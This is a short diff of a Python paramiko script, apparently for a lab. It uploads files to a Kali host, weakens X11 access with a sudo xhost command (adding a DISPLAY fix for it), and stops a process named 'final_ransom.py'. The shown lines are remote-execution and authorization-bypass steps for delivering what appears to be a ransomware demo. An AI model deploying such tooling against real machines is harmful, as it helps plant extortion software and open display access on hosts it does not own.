@@ -159,8 +159,12 @@ root.mainloop()
         sftp.close()
 
         print("[*] Bypassing X11 authorization via xhost...")
-        # EXACT XHOST WORKAROUND APPLIED HERE
-        ssh.exec_command(f"echo '{PASSWORD}' | sudo -S xhost +local:{USERNAME}")
+        
+        # The env DISPLAY=:0 fix ensures xhost talks to the correct screen
+        cmd = f"echo '{PASSWORD}' | sudo -S env DISPLAY=:0 xhost +local:{USERNAME}"
+        stdin, stdout, stderr = ssh.exec_command(cmd)
+        stdout.channel.recv_exit_status() 
+        
         time.sleep(1) 
 
         exec_cmd = (
@@ -202,7 +206,6 @@ def monitor_windows():
                 kill_ssh = paramiko.SSHClient()
                 kill_ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
                 kill_ssh.connect(TARGET_KALI, username=USERNAME, password=PASSWORD, timeout=10)
-                # Safe bracket syntax for pkill
                 kill_ssh.exec_command("pkill -f '[f]inal_ransom.py'")
                 kill_ssh.close()
                 
